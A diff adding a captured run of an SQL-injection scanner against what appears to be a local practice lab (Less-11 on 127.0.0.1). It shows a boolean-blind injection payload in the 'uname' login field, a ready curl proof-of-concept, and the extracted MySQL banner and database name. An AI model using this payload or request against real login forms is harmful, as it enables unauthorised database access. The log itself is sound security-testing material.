@@ -1,0 +1,19 @@
+$ sqlex -u http://127.0.0.1:8081/Less-11/ -d 'uname=admin&passwd=admin&submit=Submit' -b --flush-session --threads 8 --test-parameter uname --banner --current-db
+
+[INFO] testing 'POST' parameter 'uname'
+[INFO] heuristic detected possible DBMS: MySQL
+[SUCCESS] 'uname' is vulnerable
+  Backend  : MySQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  : ' AND 06819=6819-- wXyW
+  Evidence : true/false pair differentiated by Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i -X POST --data-raw 'uname=admin%27%20AND%2006819%3D6819--%20wXyW&passwd=admin&submit=Submit' 'http://127.0.0.1:8081/Less-11/'
+
+[INFO] banner: '5.5.44-0ubuntu0.14.04.1'
+[INFO] current database: 'security'
+
+[STATS] 261 requests in 0.6s
+
+[exit=0] [wall=0.6s]
